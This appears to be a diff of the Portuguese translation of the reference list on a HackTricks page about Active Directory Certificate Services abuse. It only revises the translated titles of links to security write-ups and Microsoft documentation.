-- [8] [SpecterOps – Shadow Credentials: Abuso do mapeamento de contas Key Trust para assumir contas](https://specterops.io/blog/2021/06/17/shadow-credentials-abusing-key-trust-account-mapping-for-account-takeover/)
-- [9] [CQure Academy – A história do uso (indevido) de Enhanced Key](https://cqureacademy.com/blog/enhanced-key-usage)
-- [10] [Compass Security – Relaying para o AD Certificate Services por RPC](https://blog.compass-security.com/2022/11/relaying-to-ad-certificate-services-over-rpc/)
-- [11] [hajo – ESC12: Acesso ao shell da CA do ADCS com YubiHSM](https://pkiblog.knobloch.info/esc12-shell-access-to-adcs-ca-with-yubihsm)
+- [6] [SpecterOps – Certified Pre-Owned: abuso dos Serviços de Certificados do Active Directory](https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf)
+- [7] [Oliver Lyak – Certipy 4.0: ESC9, ESC10, interface gráfica do BloodHound, novos métodos de autenticação e solicitação e muito mais](https://research.ifcr.dk/certipy-4-0-esc9-esc10-bloodhound-gui-new-authentication-and-request-methods-and-more-7237d88061f7)
+- [8] [SpecterOps – Credenciais Shadow: abuso do mapeamento de contas por confiança em chave para assumir contas](https://specterops.io/blog/2021/06/17/shadow-credentials-abusing-key-trust-account-mapping-for-account-takeover/)
+- [9] [CQure Academy – A história do uso (indevido) de chaves aprimoradas](https://cqureacademy.com/blog/enhanced-key-usage)
+- [10] [Compass Security – retransmissão para os Serviços de Certificados do AD por RPC](https://blog.compass-security.com/2022/11/relaying-to-ad-certificate-services-over-rpc/)
+- [11] [hajo – ESC12: acesso ao shell da CA do ADCS com YubiHSM](https://pkiblog.knobloch.info/esc12-shell-access-to-adcs-ca-with-yubihsm)
 - [12] [SpecterOps – Técnica de abuso ADCS ESC13](https://specterops.io/blog/2024/02/14/adcs-esc13-abuse-technique/)
 - [13] [SpecterOps – Técnica de abuso ADCS ESC14](https://specterops.io/blog/2024/02/28/adcs-esc14-abuse-technique/)
-- [14] [Wiki do Certipy – Escalação de privilégios (ESC1-ESC17)](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation)
-- [15] [TrustedSec – EKUwu: Não é apenas mais um AD CS ESC](https://trustedsec.com/blog/ekuwu-not-just-another-ad-cs-esc)
-- [16] [Furious5 – AD CS ESC16: Configuração incorreta e exploração](https://medium.com/@muneebnawaz3849/ad-cs-esc16-misconfiguration-and-exploitation-9264e022a8c6)
-- [17] [Charlie Clark – Revisitando “Delegate 2 Thyself”](https://exploit.ph/revisiting-delegate-2-thyself.html)
-- [18] [incredibleindishell/Certi-Bhai – PoC de inscrição IIS no AD CS](https://github.com/incredibleindishell/Certi-Bhai/blob/main/IIS_Privilege_escalation/cert.aspx)
-- [19] [Mannu Linux – Escalação de privilégios de IIS AppPool pelo endpoint RPC do AD CS](https://mannulinux.org/2026/08/Privilege-escalation-from-IIS-AppPool-to-NT-AuthoritySYSTEM-via-AD-CS-RPC-endpoint.html)
-- [20] [Microsoft – Identidades de Application Pool](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities)
+- [14] [Wiki do Certipy – Escalonamento de privilégios (ESC1-ESC17)](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation)
+- [15] [TrustedSec – EKUwu: não é apenas mais um ESC do AD CS](https://trustedsec.com/blog/ekuwu-not-just-another-ad-cs-esc)
+- [16] [Furious5 – AD CS ESC16: configuração incorreta e exploração](https://medium.com/@muneebnawaz3849/ad-cs-esc16-misconfiguration-and-exploitation-9264e022a8c6)
+- [17] [Charlie Clark – Revisitando “Delegue a si mesmo”](https://exploit.ph/revisiting-delegate-2-thyself.html)
+- [18] [incredibleindishell/Certi-Bhai – PoC de inscrição no AD CS pelo IIS](https://github.com/incredibleindishell/Certi-Bhai/blob/main/IIS_Privilege_escalation/cert.aspx)
+- [19] [Mannu Linux – Escalonamento de privilégios do IIS AppPool por meio do endpoint RPC do AD CS](https://mannulinux.org/2026/08/Privilege-escalation-from-IIS-AppPool-to-NT-AuthoritySYSTEM-via-AD-CS-RPC-endpoint.html)
+- [20] [Microsoft – Identidades de pools de aplicativos](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities)
 - [21] [Microsoft – ICertRequest::Submit](https://learn.microsoft.com/en-us/windows/win32/api/certcli/nf-certcli-icertrequest-submit)
 - [22] [Especificações abertas da Microsoft – S4U2self](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-sfu/02636893-7a1f-4357-af9a-b672e3e3de13)
 - [23] [OpenSSL – comando pkcs12](https://docs.openssl.org/3.6/man1/openssl-pkcs12/)
-- [24] [Microsoft – Auditar Certification Services](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/audit-certification-services)
-- [25] [Microsoft – Evento 4768: Foi solicitada uma credencial de autenticação Kerberos](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4768)
-- [26] [Microsoft – Evento 4769: Foi solicitada uma credencial de serviço Kerberos](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4769)
-- [27] [incredibleindishell/Certi-Bhai – Kit de ferramentas de exploração do AD CS com PowerShell](https://github.com/incredibleindishell/Certi-Bhai)
+- [24] [Microsoft – Serviços de Certificação de Auditoria](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/audit-certification-services)
+- [25] [Microsoft – Evento 4768: Foi solicitado um tíquete de autenticação Kerberos](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4768)
+- [26] [Microsoft – Evento 4769: Foi solicitado um tíquete de serviço Kerberos](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4769)
+- [27] [incredibleindishell/Certi-Bhai – Kit de ferramentas de exploração do AD CS para PowerShell](https://github.com/incredibleindishell/Certi-Bhai)
 
 {{#include ../../../banners/hacktricks-training.md}}
